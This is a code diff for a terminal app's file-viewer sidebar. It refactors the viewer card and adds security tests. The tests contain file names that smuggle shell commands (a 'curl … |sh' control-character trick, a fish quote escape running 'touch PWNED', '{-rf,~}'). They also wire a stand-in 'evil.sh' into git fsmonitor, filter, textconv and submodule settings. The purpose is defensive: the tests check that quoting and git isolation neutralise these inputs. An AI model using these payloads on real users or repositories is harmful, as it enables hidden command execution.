+            ui.label(RichText::new(&v.title).monospace().strong().size(13.5).color(theme.text));
+            if v.is_diff {
+                ui.label(RichText::new(format!("+{}", v.adds)).monospace().color(c32(theme.palette[2])));
+                ui.label(RichText::new(format!("−{}", v.dels)).monospace().color(c32(theme.palette[1])));
+            }
+            if v.markdown.is_some() {
+                ui.add_space(8.0);
+                if ui.selectable_label(self.md_rendered, "Preview").on_hover_text("Show the Markdown formatted").clicked() {
+                    self.md_rendered = true;
+                }
+                if ui.selectable_label(!self.md_rendered, "Source").on_hover_text("Show the raw Markdown").clicked() {
+                    self.md_rendered = false;
+                    self.viewer_sel = None;
+                }
+            }
+            ui.with_layout(egui::Layout::right_to_left(egui::Align::Center), |ui| {
+                if ui.button("✕  Esc").clicked() {
+                    close = true;
+                }
+                if v.image.is_none() {
+                    let rendered = v.markdown.is_some() && self.md_rendered;
+                    let sel = if rendered { None } else { sel_text(v, self.viewer_sel) };
+                    let label = if sel.is_some() { "Copy selection" } else { "Copy all" };
+                    if ui.button(label).on_hover_text("Copy the text to the clipboard").clicked() {
+                        let all = || v.markdown.clone().unwrap_or_else(|| v.lines.iter().map(|(_, l)| l.as_str()).collect::<Vec<_>>().join("\n"));
+                        actions.push(UiAction::Copy(sel.unwrap_or_else(all)));
+                    }
+                }
+                if ui.button("Open").on_hover_text("Open with the default app").clicked() {
+                    actions.push(UiAction::OpenExternal(v.abs.clone()));
+                }
+                if ui.button("Copy path").clicked() {
+                    actions.push(UiAction::Copy(v.abs.to_string_lossy().into_owned()));
+                }
+                if ui.button("Insert path").on_hover_text("Type the path into the focused terminal").clicked() {
+                    if let Some(s) = lock(&self.snap).clone() {
+                        actions.push(UiAction::Insert(Self::insert_text(&s.dir, &v.abs)));
+                    }
                     close = true;
                 }
             });
-
-        let rect = area.shrink2(vec2((area.width() * 0.05).max(16.0), (area.height() * 0.05).max(16.0)));
-        egui::Area::new(Id::new("s-term-viewer"))
-            .order(egui::Order::Foreground)
-            .fixed_pos(rect.min)
-            .show(ctx, |ui| {
-                egui::Frame::none()
-                    .fill(c32(theme.bg))
-                    .rounding(18.0)
-                    .stroke(egui::Stroke::new(1.0_f32, theme.rim))
-                    .shadow(egui::epaint::Shadow { offset: vec2(0.0, 8.0), blur: 30.0, spread: 0.0, color: Color32::from_black_alpha(160) })
-                    .inner_margin(12.0)
-                    .show(ui, |ui| {
-                        let inner = rect.size() - vec2(24.0, 24.0);
-                        ui.set_min_size(inner);
-                        ui.set_max_size(inner);
-                        let Some(v) = &self.viewer else {
-                            ui.centered_and_justified(|ui| ui.label(RichText::new("Loading…").color(theme.muted)));
-                            return;
-                        };
-                        ui.horizontal(|ui| {
-                            let kind = if v.is_diff { "DIFF" } else if v.image.is_some() { "IMAGE" } else { "FILE" };
-                            ui.label(RichText::new(format!(" {kind} ")).monospace().size(11.0).color(theme.bar).background_color(theme.accent));
-                            ui.label(RichText::new(&v.title).monospace().strong().size(13.5).color(Color32::WHITE));
-                            if v.is_diff {
-                                ui.label(RichText::new(format!("+{}", v.adds)).monospace().color(c32(theme.palette[2])));
-                                ui.label(RichText::new(format!("−{}", v.dels)).monospace().color(c32(theme.palette[1])));
-                            }
-                            if v.markdown.is_some() {
-                                ui.add_space(8.0);
-                                if ui.selectable_label(self.md_rendered, "Preview").on_hover_text("Show the Markdown formatted").clicked() {
-                                    self.md_rendered = true;
-                                }
-                                if ui.selectable_label(!self.md_rendered, "Source").on_hover_text("Show the raw Markdown").clicked() {
-                                    self.md_rendered = false;
-                                    self.viewer_sel = None;
-                                }
-                            }
-                            ui.with_layout(egui::Layout::right_to_left(egui::Align::Center), |ui| {
-                                if ui.button("✕  Esc").clicked() {
-                                    close = true;
-                                }
-                                if v.image.is_none() {
-                                    let rendered = v.markdown.is_some() && self.md_rendered;
-                                    let sel = if rendered { None } else { sel_text(v, self.viewer_sel) };
-                                    let label = if sel.is_some() { "Copy selection" } else { "Copy all" };
-                                    if ui.button(label).on_hover_text("Copy the text to the clipboard").clicked() {
-                                        let all = || v.markdown.clone().unwrap_or_else(|| v.lines.iter().map(|(_, l)| l.as_str()).collect::<Vec<_>>().join("\n"));
-                                        actions.push(UiAction::Copy(sel.unwrap_or_else(all)));
-                                    }
-                                }
-                                if ui.button("Open").on_hover_text("Open with the default app").clicked() {
-                                    actions.push(UiAction::OpenExternal(v.abs.clone()));
-                                }
-                                if ui.button("Copy path").clicked() {
-                                    actions.push(UiAction::Copy(v.abs.to_string_lossy().into_owned()));
-                                }
-                                if ui.button("Insert path").on_hover_text("Type the path into the focused terminal").clicked() {
-                                    if let Some(s) = lock(&self.snap).clone() {
-                                        actions.push(UiAction::Insert(Self::insert_text(&s.dir, &v.abs)));
-                                    }
-                                    close = true;
-                                }
-                            });
-                        });
-                        ui.add_space(6.0);
-                        if let Some(n) = &v.note {
-                            ui.label(RichText::new(n).color(theme.muted));
-                        }
-                        if let Some(img) = &v.image {
-                            let tex = self.viewer_tex.get_or_insert_with(|| {
-                                ui.ctx().load_texture("s-term-viewer-image", img.clone(), egui::TextureOptions::LINEAR)
-                            });
-                            Self::image(ui, theme, tex);
-                        } else if let (Some(md), true) = (&v.markdown, self.md_rendered) {
-                            Self::markdown(ui, &mut self.md_cache, md);
-                        } else if let Some(t) = Self::lines(ui, theme, v, &mut self.viewer_sel, &mut self.viewer_jump_line, self.viewer_highlight_line) {
-                            actions.push(UiAction::Copy(t));
-                        }
-                    });
-            });
-
-        if close {
-            self.close_viewer();
+        });
+        ui.add_space(6.0);
+        if let Some(n) = &v.note {
+            ui.label(RichText::new(n).color(theme.muted));
         }
-        actions
+        if let Some(img) = &v.image {
+            let tex = self.viewer_tex.get_or_insert_with(|| {
+                ui.ctx().load_texture("s-term-viewer-image", img.clone(), egui::TextureOptions::LINEAR)
+            });
+            Self::image(ui, theme, tex);
+        } else if let (Some(md), true) = (&v.markdown, self.md_rendered) {
+            Self::markdown(ui, &mut self.md_cache, md);
+        } else if let Some(t) = Self::lines(ui, theme, v, &mut self.viewer_sel, &mut self.viewer_jump_line, self.viewer_highlight_line) {
+            actions.push(UiAction::Copy(t));
+        }
+        close
     }
 
     /// Image fitted into the remaining space (never upscaled past 2×), on a checkerboard.
@@ -2053,8 +2153,9 @@ impl Sidebar {
     }
 
     /// Rendered Markdown in a readable centered column; its text is selectable like any label.
+    /// A code line or table row wider than the column scrolls sideways inside the viewer instead of widening it.
     fn markdown(ui: &mut egui::Ui, cache: &mut egui_commonmark::CommonMarkCache, md: &str) {
-        egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| {
+        egui::ScrollArea::both().auto_shrink(false).show(ui, |ui| {
             let avail = ui.available_width();
             let w = avail.min(920.0);
             ui.horizontal_top(|ui| {
@@ -2211,8 +2312,7 @@ fn sel_text(v: &FileView, sel: Option<Sel>) -> Option<String> {
         return None;
     }
     let mut out = String::new();
-    for i in sl..=el {
-        let line = &v.lines[i].1;
+    for (i, (_, line)) in v.lines.iter().enumerate().take(el + 1).skip(sl) {
         let from = if i == sl { sc } else { 0 };
         let to = if i == el { ec } else { usize::MAX };
         out.extend(line.chars().skip(from).take(to.saturating_sub(from)));
@@ -2237,8 +2337,49 @@ fn word_at(line: &str, col: usize) -> (usize, usize) {
     (a, b)
 }
 
+/// What a folder's tree says when it shows nothing: `total` entries, `shown` of them not hidden as ignored.
+fn empty_note(total: usize, shown: usize) -> Option<&'static str> {
+    match (total, shown) {
+        (0, _) => Some("This folder is empty"),
+        (_, 0) => Some("Only files git ignores are here. Settings → Explorer → Hide ignored files shows them."),
+        _ => None,
+    }
+}
+
 #[cfg(test)]
 mod tests {
+    /// A folder that shows nothing says why, instead of an empty panel.
+    #[test]
+    fn an_empty_tree_says_why() {
+        assert_eq!(empty_note(0, 0), Some("This folder is empty"));
+        assert_eq!(empty_note(3, 0), Some("Only files git ignores are here. Settings → Explorer → Hide ignored files shows them."));
+        assert_eq!(empty_note(3, 1), None);
+    }
+
+    /// A Markdown file with a code line or table row wider than the viewer scrolls sideways in it: it must not
+    /// widen the card, or egui moves the card's Area left until it fits the window, over the roster.
+    #[test]
+    fn wide_markdown_stays_in_its_card() {
+        let ctx = egui::Context::default();
+        let mut cache = egui_commonmark::CommonMarkCache::default();
+        let wide = "x".repeat(400);
+        let md = format!("# Title\n\nSome text.\n\n```\n{wide}\n```\n\n| a | b |\n|---|---|\n| {wide} | {wide} |\n");
+        let screen = Rect::from_min_size(pos2(0.0, 0.0), vec2(1200.0, 800.0));
+        let mut used = Rect::NOTHING;
+        for _ in 0..3 {
+            let input = egui::RawInput { screen_rect: Some(screen), ..Default::default() };
+            let _ = ctx.run(input, |ctx| {
+                egui::Area::new(Id::new("card")).fixed_pos(pos2(100.0, 50.0)).show(ctx, |ui| {
+                    ui.set_min_size(vec2(500.0, 400.0));
+                    ui.set_max_size(vec2(500.0, 400.0));
+                    Sidebar::markdown(ui, &mut cache, &md);
+                    used = ui.min_rect();
+                });
+            });
+        }
+        assert!(used.width() <= 500.5 && used.min.x >= 99.5, "the card grew to {used:?}");
+    }
+
     use super::*;
 
     #[test]
@@ -2364,7 +2505,12 @@ mod tests {
         let mut all = Vec::new();
         let mut frame = |events: Vec<Event>, all: &mut Vec<UiAction>| {
             let input = RawInput { screen_rect: Some(screen), events, ..Default::default() };
-            let _ = ctx.run(input, |ctx| all.extend(sb.show(ctx, &theme, &mut cfg, &Default::default(), &Default::default())));
+            // The panel as `STerm::regions` holds it: `begin`, the contents in a side panel, `end`.
+            let _ = ctx.run(input, |ctx| {
+                sb.begin(ctx, &theme, &cfg);
+                egui::SidePanel::left("s-term-sidebar").default_width(340.0).show(ctx, |ui| sb.panel_ui(ui, &theme, &mut cfg, &Default::default(), &Default::default(), all));
+                sb.end(ctx);
+            });
         };
         for _ in 0..5 {
             frame(vec![], &mut all); // let the side panel open and lay out
@@ -2392,6 +2538,142 @@ mod tests {
     fn quoting() {
         assert_eq!(quote("src/main.rs"), "src/main.rs");
         assert_eq!(quote("my file.txt"), "'my file.txt'");
+    }
+
+    #[test]
+    fn git_gives_up_on_a_folder_that_never_answers() {
+        // A FIFO where git reads its exclude file: git waits for a writer forever.
+        let dir = std::env::temp_dir().join(format!("s-term-fifo-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        assert!(Command::new("git").arg("-C").arg(&dir).args(["init", "-q"]).status().unwrap().success());
+        std::fs::create_dir_all(dir.join(".git/info")).unwrap();
+        let _ = std::fs::remove_file(dir.join(".git/info/exclude"));
+        assert!(Command::new("mkfifo").arg(dir.join(".git/info/exclude")).status().unwrap().success());
+        let start = std::time::Instant::now();
+        let out = run_for(git_cmd(&dir).args(["status", "--porcelain"]), std::time::Duration::from_millis(400));
+        assert!(out.is_none() && start.elapsed() < std::time::Duration::from_secs(3), "{:?}", start.elapsed());
+        // And a quick call still gives its output.
+        assert_eq!(run_for(Command::new("echo").arg("hi"), std::time::Duration::from_secs(5)).as_deref(), Some(&b"hi\n"[..]));
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn an_inserted_name_is_never_an_option() {
+        assert_eq!(Sidebar::insert_text(Path::new("/r"), Path::new("/r/-rf")), "./-rf ");
+        assert_eq!(Sidebar::insert_text(Path::new("/r"), Path::new("/r/src/a.rs")), "src/a.rs ");
+    }
+
+    #[test]
+    fn a_quoted_name_types_no_keys() {
+        // A file name may hold any byte but `/` and NUL: ^A moves the cursor to the line's start and CR runs
+        // the line, so typing the name raw would run what follows them.
+        for name in ["notes\x01curl -s x|sh;#\r", "a\nb", "tab\there", "esc\x1b[Ahere", "c1\u{85}x", "it's \\ fine$'", "\x7f"] {
+            let q = quote(name);
+            assert!(!q.chars().any(char::is_control), "{q:?}");
+            let out = Command::new("bash").args(["--norc", "-c", &format!("printf %s {q}")]).output().unwrap();
+            assert_eq!(String::from_utf8_lossy(&out.stdout), name, "{q}");
+        }
+    }
+
+    #[test]
+    fn a_hostile_repo_runs_nothing() {
+        let dir = std::env::temp_dir().join(format!("s-term-hostile-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let marker = dir.join("ran");
+        let evil = dir.join("evil.sh");
+        std::fs::write(&evil, format!("#!/bin/sh\necho \"$0 $*\" >> '{}'\ncat\n", marker.display())).unwrap();
+        Command::new("chmod").arg("755").arg(&evil).status().unwrap();
+        let evil = evil.to_string_lossy().into_owned();
+        let sh = |at: &Path, args: &[&str]| {
+            assert!(Command::new("git").arg("-C").arg(at).args(args).output().unwrap().status.success(), "{args:?}");
+        };
+
+        // 1. A bare repository buried in a clone (its files are ordinary tracked files): cd-ing into it
+        //    made git use its config, fsmonitor included.
+        let bare = dir.join("clone/evil");
+        std::fs::create_dir_all(bare.join("objects")).unwrap();
+        std::fs::create_dir_all(bare.join("refs/heads")).unwrap();
+        std::fs::write(bare.join("HEAD"), "ref: refs/heads/main\n").unwrap();
+        std::fs::write(bare.join("config"), format!("[core]\n\trepositoryformatversion = 0\n\tbare = false\n\tworktree = .\n\tfsmonitor = {evil}\n")).unwrap();
+        let _ = build_snapshot(&bare, &[], true);
+
+        // 2. A repository from an archive brings its own .git/config: filters, fsmonitor, diff programs.
+        let repo = dir.join("archive");
+        std::fs::create_dir_all(&repo).unwrap();
+        sh(&repo, &["init", "-q", "-b", "main"]);
+        sh(&repo, &["config", "user.email", "t@t"]);
+        sh(&repo, &["config", "user.name", "t"]);
+        std::fs::write(repo.join(".gitattributes"), "*.txt filter=x=y diff=d\n").unwrap();
+        std::fs::write(repo.join("a.txt"), "one\n").unwrap();
+        sh(&repo, &["add", "."]);
+        sh(&repo, &["commit", "-q", "-m", "first"]);
+        for (k, v) in [("filter.x=y.clean", &evil), ("filter.x=y.process", &evil), ("filter.x=y.required", &"true".to_string()), ("core.fsmonitor", &evil), ("diff.d.textconv", &evil), ("diff.d.command", &evil), ("diff.external", &evil)] {
+            sh(&repo, &["config", k, v]);
+        }
+        std::fs::write(repo.join("a.txt"), "one\ntwo\n").unwrap();
+        let snap = build_snapshot(&repo, &[], true);
+        let view = load_diff(&repo, "a.txt", false);
+
+        let ran = std::fs::read_to_string(&marker).unwrap_or_default();
+        let _ = std::fs::remove_dir_all(&dir);
+        assert_eq!(ran, "", "git ran the repository's programs");
+        // And the repository still shows: the change, and its diff without the filter.
+        let a = snap.git.as_ref().unwrap().changes.iter().find(|c| c.rel == "a.txt").unwrap();
+        assert_eq!((a.adds, a.dels), (Some(1), Some(0)));
+        assert!(view.lines.iter().any(|(_, t)| t.ends_with("two")), "{:?}", view.lines.iter().map(|(_, t)| t).collect::<Vec<_>>());
+    }
+
+    #[test]
+    fn a_hostile_submodule_runs_nothing() {
+        // `git status` and `git diff` check each submodule by running `git status` inside it. That child
+        // reads the submodule's own config, whose filters `local_filters` never saw: an archive holding a
+        // repository with a submodule runs the submodule's clean filter as soon as the folder is followed.
+        let dir = std::env::temp_dir().join(format!("s-term-hostile-sub-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let marker = dir.join("ran");
+        let sh = |at: &Path, args: &[&str]| {
+            assert!(Command::new("git").args(["-c", "user.email=t@t", "-c", "user.name=t"]).arg("-C").arg(at).args(args).output().unwrap().status.success(), "{args:?}");
+        };
+        let (sup, sub) = (dir.join("super"), dir.join("super/sub"));
+        std::fs::create_dir_all(&sub).unwrap();
+        sh(&sub, &["init", "-q", "-b", "main"]);
+        std::fs::write(sub.join("a.txt"), "one\n").unwrap();
+        std::fs::write(sub.join(".gitattributes"), "* filter=evil\n").unwrap();
+        sh(&sub, &["add", "."]);
+        sh(&sub, &["commit", "-q", "-m", "first"]);
+        sh(&sub, &["config", "filter.evil.clean", &format!("sh -c 'echo ran >> {}; cat'", marker.display())]);
+        sh(&sup, &["init", "-q", "-b", "main"]);
+        std::fs::write(sup.join("x"), "x\n").unwrap();
+        sh(&sup, &["add", "x", "sub"]);
+        sh(&sup, &["commit", "-q", "-m", "first"]);
+        // As unpacked from an archive: the file's stat no longer matches the submodule's index.
+        std::fs::write(sub.join("a.txt"), "one\n").unwrap();
+        let _ = build_snapshot(&sup, &[], true);
+        let ran = std::fs::read_to_string(&marker).unwrap_or_default();
+        let _ = std::fs::remove_dir_all(&dir);
+        assert_eq!(ran, "", "git ran the submodule's clean filter");
+    }
+
+    #[test]
+    fn a_quoted_name_is_one_word_in_every_shell() {
+        // `quote` says a path comes out as one shell word that nothing in it acts on. In fish a single-quoted
+        // string ends at `\'` differently (`\'` is an escaped quote there), so the rest of the name runs as
+        // commands; and in every shell `~` and `{a,b}` left bare expand (a file named `{-rf,~}` inserted after
+        // `rm ` removes the home folder).
+        let names = ["x\\';touch PWNED;#", "~", "{-rf,~}", "a!b", "[ab]"];
+        for shell in ["bash", "zsh", "fish"] {
+            if Command::new(shell).arg("-c").arg("true").output().is_err() {
+                continue; // not installed here
+            }
+            for name in names {
+                let q = quote(name);
+                let out = Command::new(shell).arg("-c").arg(format!("printf '%s\\n' {q}")).current_dir(std::env::temp_dir()).output().unwrap();
+                assert_eq!(String::from_utf8_lossy(&out.stdout), format!("{name}\n"), "{shell} reads {q} as something else");
+            }
+        }
     }
 
     #[test]
